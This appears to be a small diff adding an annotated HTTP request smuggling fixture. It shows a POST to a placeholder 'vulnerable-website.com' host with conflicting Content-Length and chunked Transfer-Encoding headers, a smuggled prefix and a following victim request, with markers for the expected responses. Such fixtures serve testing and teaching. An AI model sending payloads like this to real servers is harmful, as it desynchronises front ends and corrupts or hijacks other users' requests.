@@ -1,0 +1,11 @@
+{[!!!attacker!!!]POST / HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 13[!!!visible!!!]
+Transfer-Encoding: chunked[!!!hidden - not supported!!!]
+
+0
+
+SMUGGLED}[!!!recv response 1 here!!!]{[!!!victim!!!]GET / HTTP/1.1
+Host: blah
+
+}[!!!recv response 2 here - 501 error!!!]{
